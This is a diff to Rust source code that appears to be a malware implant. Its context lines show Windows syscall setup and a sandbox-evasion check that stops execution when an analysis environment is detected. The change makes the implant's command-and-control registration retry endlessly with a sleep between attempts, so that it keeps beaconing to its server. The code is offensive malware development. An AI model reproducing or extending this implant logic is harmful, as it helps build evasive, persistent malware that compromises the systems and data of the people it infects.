@@ -37,7 +37,6 @@ pub fn run() {
     #[cfg(target_os = "windows")]
     let _ = crate::syscall::init();
 
-
     if crate::evasion::abort_if_sandboxed() {
         return;
     }
@@ -115,13 +114,22 @@ pub fn run() {
 
 fn register(ch: &mut dyn crate::channel::Channel) -> Result<Session, ()> {
     let reg_req = build_registration_request();
-    let resp = ch.register(&reg_req, PATH_REGISTER).map_err(|_| ())?;
-    let session_key = crate::crypto::derive_session_key(&resp.server_pubkey).map_err(|_| ())?;
-    Ok(Session {
-        id: resp.session_id,
-        server_pubkey: resp.server_pubkey,
-        session_key,
-    })
+    loop {
+        match ch.register(&reg_req, PATH_REGISTER) {
+            Ok(resp) => {
+                let session_key = crate::crypto::derive_session_key(&resp.server_pubkey)
+                    .map_err(|_| ())?;
+                return Ok(Session {
+                    id: resp.session_id,
+                    server_pubkey: resp.server_pubkey,
+                    session_key,
+                });
+            }
+            Err(_) => {
+                std::thread::sleep(Duration::from_secs(SLEEP_SECS));
+            }
+        }
+    }
 }
 
 fn build_registration_request() -> crate::task::RegisterRequest {
